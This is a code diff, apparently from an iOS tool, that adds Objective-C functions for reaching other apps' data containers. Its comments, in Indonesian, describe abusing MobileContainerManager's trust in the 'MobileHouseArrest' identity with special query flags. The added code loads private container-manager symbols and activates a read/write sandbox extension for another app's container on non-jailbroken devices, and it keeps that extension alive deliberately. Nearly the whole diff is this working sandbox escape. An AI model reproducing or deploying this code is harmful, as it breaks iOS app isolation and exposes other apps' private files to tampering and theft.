@@ -290,6 +290,93 @@ static NSString *lx_resolve_via_mcm(NSString *bundleID) {
     return nil;
 }
 
+// ============================================================ container via MHA
+// MobileContainerManager mempercayai CodeDirectory identifier sebagai kunci
+// otorisasi. Dengan bundle id "com.apple.mobile.MobileHouseArrest", query
+// class-2 + flags 0x900000000 mengembalikan container app lain, dan
+// container_object_sandbox_extension_activate memberi R/W selama aktif.
+// Referensi: 0xjohnnydev/MobileHouseArrest-PoC
+
+#import <xpc/xpc.h>
+#import <fcntl.h>
+
+typedef void *lx_cquery_t;
+typedef void *lx_cobject_t;
+
+static void *lx_cm_lib(void) {
+    static void *lib = NULL;
+    static BOOL tried = NO;
+    if (!tried) {
+        tried = YES;
+        lib = dlopen("/usr/lib/system/libsystem_containermanager.dylib",
+                     RTLD_NOW | RTLD_LOCAL);
+    }
+    return lib;
+}
+
+static NSString *lx_mha_activate(NSString *bundleID, uint64_t flags) {
+    void *lib = lx_cm_lib();
+    if (!lib) return nil;
+
+    lx_cquery_t  (*q_create)(void)                  = dlsym(lib, "container_query_create");
+    void         (*q_class)(lx_cquery_t, uint64_t)   = dlsym(lib, "container_query_set_class");
+    void         (*q_ids)(lx_cquery_t, xpc_object_t) = dlsym(lib, "container_query_set_identifiers");
+    void         (*q_flags)(lx_cquery_t, uint64_t)   = dlsym(lib, "container_query_operation_set_flags");
+    void         (*q_part)(lx_cquery_t, uint64_t)    = dlsym(lib, "container_query_operation_set_part");
+    lx_cobject_t (*q_result)(lx_cquery_t)            = dlsym(lib, "container_query_get_single_result");
+    void         (*q_free)(lx_cquery_t)              = dlsym(lib, "container_query_free");
+    lx_cobject_t (*o_copy)(lx_cobject_t)             = dlsym(lib, "container_object_copy");
+    const char * (*o_path)(lx_cobject_t)             = dlsym(lib, "container_object_get_path");
+    char *       (*o_token)(lx_cobject_t)            = dlsym(lib, "container_copy_sandbox_token");
+    bool         (*o_activate)(lx_cobject_t, bool)   = dlsym(lib, "container_object_sandbox_extension_activate");
+
+    if (!q_create || !q_class || !q_ids || !q_flags || !q_result || !q_free ||
+        !o_copy || !o_path || !o_token || !o_activate) {
+        LOG(@"MCM: simbol tidak lengkap");
+        return nil;
+    }
+
+    lx_cquery_t q = q_create();
+    if (!q) return nil;
+    q_class(q, 2);                       // 2 = app data container
+    xpc_object_t ids = xpc_string_create(bundleID.UTF8String);
+    q_ids(q, ids);
+#if !OS_OBJECT_USE_OBJC
+    xpc_release(ids);
+#endif
+    q_flags(q, flags);
+    if (q_part) q_part(q, 0);
+
+    lx_cobject_t borrowed = q_result(q);
+    lx_cobject_t obj = borrowed ? o_copy(borrowed) : NULL;
+    if (!obj) { q_free(q); return nil; }
+
+    NSString *root = [NSString stringWithUTF8String:o_path(obj)];
+    char *tok = o_token(obj);
+    BOOL tokenOK = tok && tok[0] != '\0';
+    if (tok) free(tok);
+    BOOL ok = tokenOK && o_activate(obj, false);
+    LOG(@"MHA %@ -> %@ flags=0x%llx token=%d active=%d",
+        bundleID, root, (unsigned long long)flags, tokenOK, ok);
+    q_free(q);
+
+    if (!ok) return nil;
+    // obj sengaja TIDAK di-free: extension hidup selama objek ada.
+    static NSMutableArray *keep = nil;
+    if (!keep) keep = [NSMutableArray array];
+    [keep addObject:[NSValue valueWithPointer:obj]];
+    return root;
+}
+
+static NSString *lx_container_for_bundle(NSString *bundleID) {
+    static const uint64_t fs[3] = { 0x900000000ULL, 0x8100000000ULL, 0x0ULL };
+    for (int i = 0; i < 3; i++) {
+        NSString *p = lx_mha_activate(bundleID, fs[i]);
+        if (p.length) return p;
+    }
+    return nil;
+}
+
 static NSString *lx_container(NSString *bundleID) {
     // 1) MobileHouseArrest — jalan di non-JB, memberi sandbox extension R/W
     NSString *mha = lx_container_for_bundle(bundleID);
@@ -302,10 +389,6 @@ static NSString *lx_container(NSString *bundleID) {
     if (m) LOG(@"container via MCM: %@", m);
     return m;
 }
-
-// forward decls
-static NSString *lx_container_for_bundle(NSString *bundleID);
-static void *lx_cm_lib(void);
 
 // ============================================================ patch / restore
 static NSDictionary *lx_apply(LXConfig *cfg) {
